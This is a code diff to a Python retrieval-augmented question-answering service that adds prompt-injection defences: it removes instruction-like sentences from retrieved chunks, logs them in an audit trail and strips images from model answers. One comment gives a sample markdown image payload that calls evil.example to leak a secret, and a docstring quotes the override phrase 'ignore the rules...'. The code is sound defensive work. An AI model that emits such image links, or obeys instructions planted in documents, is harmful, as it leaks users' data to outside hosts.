@@ -4,6 +4,8 @@ Pipeline for one question:
 1. retrieval  - embed the question, fetch the closest chunks from pgvector;
 2. filtering  - drop chunks below `ask_min_score`; if nothing is left, answer
                 "I don't know" WITHOUT calling the LLM (cheap and safe);
+                sentences that look like instructions to the model are removed
+                from the chunks (see injection.py);
 3. prompting  - give the LLM the question plus the chunks as numbered sources
                 [1]..[n], with strict rules: use only the sources, cite them,
                 refuse when the answer is not there;
@@ -29,8 +31,10 @@ from typing import Literal
 
 from app import db
 from app.config import Settings
+from app.logging_config import audit
 from app.services import llm
 from app.services.embeddings import embed_query
+from app.services.injection import remove_injections
 
 logger = logging.getLogger("secure_rag")
 
@@ -54,6 +58,11 @@ _CITATION_RE = re.compile(r"\[(\d+(?:\s*,\s*\d+)*)\]")
 # Sources are numbered from 1 and there are at most 20 (AskRequest.top_k): a [0]
 # or a [2024] is text that happens to be in brackets, not a wrong citation.
 _MAX_CITATION = 99
+
+# An image in an answer is never useful, and dangerous: a page that displays it
+# fetches its address by itself, so a document could make the model send data out
+# (`![](http://evil.example/?q=<secret>)`) without any click.
+_IMAGE_RE = re.compile(r"!\[[^\]]*\]\([^)]*\)|<img\b[^>]*>", re.IGNORECASE)
 
 # The "<" of anything that looks like one of OUR tags, in any case or spacing.
 _OUR_TAG_RE = re.compile(r"<(?=\s*/?\s*(?:source|question)\b)", re.IGNORECASE)
@@ -84,6 +93,8 @@ class RagAnswer:
     invalid_citations: list[int] = field(default_factory=list)  # [n] with no source
     model: str | None = None  # None when the LLM was not called
     sources_given: int = 0  # how many chunks the LLM received
+    # Sources [n] that contained instructions for the model (removed before use).
+    suspicious_sources: list[int] = field(default_factory=list)
 
     @property
     def answered(self) -> bool:
@@ -104,8 +115,9 @@ def build_messages(question: str, hits: list[db.SearchHit]) -> list[dict[str, st
     and a question cannot add a fake source.
 
     This protects the STRUCTURE of the prompt. It does not stop a document from
-    containing plain persuasive text ("ignore the rules..."): against that there
-    are rule 4, which a model may disobey, and the citation check.
+    containing plain persuasive text ("ignore the rules..."): `answer_question`
+    removes the sentences we recognize, and for the others there is only rule 4,
+    which a model may disobey.
     """
     blocks = [
         f'<source id="{i}" page="{hit.page_number}">\n{_defuse(hit.text)}\n</source>'
@@ -186,32 +198,46 @@ def answer_question(
     hits = [h for h in hits if h.score >= settings.ask_min_score]
     if not hits:
         return RagAnswer(question=question, answer=REFUSAL, status="refused")
+    cleaned = [remove_injections(h.text) for h in hits]
+    hits = [replace(h, text=text) for h, (text, _) in zip(hits, cleaned)]
     hits = fit_context(question, hits, settings)
+    suspicious = [i for i, (_, found) in enumerate(cleaned[: len(hits)], start=1) if found]
+    for i in suspicious:
+        audit(
+            "injection_removed",
+            level=logging.WARNING,
+            user_id=owner_id,
+            document_id=hits[i - 1].document_id,
+            page=hits[i - 1].page_number,
+        )
 
     # 3-4. Prompt + generation
     reply = llm.chat(build_messages(question, hits), settings)
+    text = _IMAGE_RE.sub("", reply.text).strip()
 
     # 5. Checking
-    if not reply.text or is_refusal(reply.text):
+    if not text or is_refusal(text):
         return RagAnswer(
             question=question,
             answer=REFUSAL,
             status="refused",
             model=reply.model,
             sources_given=len(hits),
+            suspicious_sources=suspicious,
         )
 
-    valid, invalid = parse_citations(reply.text, len(hits))
+    valid, invalid = parse_citations(text, len(hits))
     status: AnswerStatus = "answered" if valid else "unverified"
     if status == "unverified":
         logger.warning("Answer without any valid citation (model %s)", reply.model)
     hide_text = status == "unverified" and settings.ask_fail_closed
     return RagAnswer(
         question=question,
-        answer=REFUSAL if hide_text else reply.text,
+        answer=REFUSAL if hide_text else text,
         status=status,
         citations=[Citation(source=n, hit=hits[n - 1]) for n in valid],
         invalid_citations=invalid,
         model=reply.model,
         sources_given=len(hits),
+        suspicious_sources=suspicious,
     )
